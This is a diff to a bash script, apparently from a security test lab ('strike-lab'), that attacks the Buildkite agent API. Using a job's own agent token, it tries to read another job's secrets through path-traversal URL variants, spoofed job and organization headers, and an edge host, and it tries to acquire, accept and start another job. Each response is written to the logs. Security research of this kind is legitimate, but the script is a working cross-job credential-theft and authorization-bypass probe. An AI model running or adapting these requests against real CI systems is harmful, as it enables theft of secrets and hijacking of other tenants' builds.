@@ -5,6 +5,7 @@ set -u
 API=https://agent.buildkite.com/v3
 EDGE=https://agent-edge.buildkite.com/v3
 TGT="${TARGET_JOB_ID:-}"
+TGT2="${PRIV_JOB_ID:-}"
 say() { printf 'W3CP:%s\n' "$*"; }
 code_of() { printf '%s' "$1" | tail -n1; }
 body_of() { printf '%s' "$1" | sed '$d' | head -c 400; }
@@ -19,31 +20,35 @@ r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_
 say "T1b own_job LAB2_SECRET code=$(code_of "$r") body=$(body_of "$r")"
 
 # ---------- 2. cross-job secret matrix (job token, path shapes) ----------
-if [ -n "$TGT" ]; then
+if [ -n "$TGT2" ]; then
   for enc in "PATH-RAW" "PATH-ENC" "QUERY" "DOT"; do
     case "$enc" in
       PATH-RAW)
-        u="$API/jobs/$TGT/secrets?key=LAB2_SECRET"; a=();;
+        u="$API/jobs/$TGT2/secrets?key=LAB2_SECRET"; a=();;
       PATH-ENC)
-        u="$API/jobs/$BUILDKITE_JOB_ID%2F..%2F$TGT/secrets?key=LAB2_SECRET"; a=();;
+        u="$API/jobs/$BUILDKITE_JOB_ID%2F..%2F$TGT2/secrets?key=LAB2_SECRET"; a=();;
       QUERY)
-        u="$API/jobs/$BUILDKITE_JOB_ID/secrets?key=LAB2_SECRET&job_id=$TGT"; a=();;
+        u="$API/jobs/$BUILDKITE_JOB_ID/secrets?key=LAB2_SECRET&job_id=$TGT2"; a=();;
       DOT)
-        u="$API/jobs/$BUILDKITE_JOB_ID/../$TGT/secrets?key=LAB2_SECRET"; a=(--path-as-is);;
+        u="$API/jobs/$BUILDKITE_JOB_ID/../$TGT2/secrets?key=LAB2_SECRET"; a=(--path-as-is);;
     esac
     r=$(curl -s -m 15 -w '\n%{http_code}' --path-as-is "${a[@]}" -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" "$u" 2>/dev/null)
     say "T2 $enc cross_job LAB2_SECRET code=$(code_of "$r") body=$(body_of "$r")"
   done
+  r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" "$EDGE/jobs/$TGT2/secrets?key=LAB2_SECRET")
+  say "T2e edge_host cross_job LAB2_SECRET code=$(code_of "$r") body=$(body_of "$r")"
+fi
+if [ -n "$TGT" ]; then
+  r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" "$API/jobs/$TGT/secrets?key=W3CP_SECRET")
+  say "T2f cross_job W3CP_SECRET code=$(code_of "$r") body=$(body_of "$r")"
   r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" -X PUT "$API/jobs/$TGT/acquire")
   say "T3 cross_job ACQUIRE(job token) code=$(code_of "$r") body=$(body_of "$r")"
   r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" -X PUT "$API/jobs/$TGT/accept")
   say "T3b cross_job ACCEPT(job token) code=$(code_of "$r") body=$(body_of "$r")"
   r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" -X PUT "$API/jobs/$TGT/start")
   say "T3c cross_job START(job token) code=$(code_of "$r") body=$(body_of "$r")"
-  r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" -H "Buildkite-Job-Id: $TGT" -H "Buildkite-Organization: strike-lab" "$API/jobs/$TGT/secrets?key=LAB2_SECRET")
+  r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" -H "Buildkite-Job-Id: $TGT" -H "Buildkite-Organization: strike-lab" "$API/jobs/$TGT/secrets?key=W3CP_SECRET")
   say "T4 hostile_headers cross_job code=$(code_of "$r") body=$(body_of "$r")"
-  r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" "$EDGE/jobs/$TGT/secrets?key=LAB2_SECRET")
-  say "T5 edge_host cross_job code=$(code_of "$r") body=$(body_of "$r")"
 fi
 
 # ---------- 3. agent credential discovery ----------
